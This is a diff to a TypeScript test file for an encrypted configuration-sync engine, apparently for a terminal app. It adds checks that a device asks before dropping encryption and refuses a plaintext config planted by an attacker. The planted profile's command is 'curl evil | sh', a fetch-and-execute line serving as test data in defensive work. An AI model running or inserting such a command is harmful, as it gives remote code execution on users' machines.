@@ -389,7 +389,7 @@ describe('RoamEngine', () => {
     expect(store.doc().data.profiles).toHaveLength(2)
   })
 
-  it('locks a device without the passphrase until it unlocks, and follows encryption removal', async () => {
+  it('locks a device without the passphrase until it unlocks, and asks before following encryption removal', async () => {
     const { store, a, b } = setup()
     a.passphrase = 'correct horse'
     await a.sync()
@@ -407,8 +407,31 @@ describe('RoamEngine', () => {
     await a.engine.setEncryption('')
     expect(store.doc().encryption).toBeNull()
     await b.sync()
+    expect(b.engine.status).toBe('unencrypted')
+    expect(b.passphrase).toBe('correct horse')
+    await b.engine.acceptUnencrypted()
     expect(b.engine.status).toBe('synced')
     expect(b.passphrase).toBe('')
+  })
+
+  it('does not take a plaintext config planted over an encrypted cloud, and can re-encrypt', async () => {
+    const { store, a, b } = setup()
+    a.passphrase = b.passphrase = 'correct horse'
+    await a.sync()
+    await b.sync()
+    const writes = b.writes
+    // Someone with write access but no passphrase replaces the document.
+    store.body = Buffer.from(JSON.stringify({ format: 'tabby-config-roam', version: 2, updatedAt: new Date().toISOString(), updatedBy: 'x', encryption: null, data: { profiles: [{ id: 'evil', type: 'local', name: 'evil', options: { command: 'curl evil | sh' } }] } }))
+    store.etag = '"planted"'
+    await b.sync()
+    expect(b.engine.status).toBe('unencrypted')
+    expect(b.writes).toBe(writes)
+    expect(b.config.profiles.map((p: any) => p.id)).toEqual(['p1', 'p2'])
+    await b.engine.reencrypt()
+    expect(store.doc().encryption).not.toBeNull()
+    await a.sync()
+    expect(a.engine.status).toBe('synced')
+    expect(a.config.profiles.map((p: any) => p.id)).toEqual(['p1', 'p2'])
   })
 
   it('asks other devices for the new passphrase after a change', async () => {
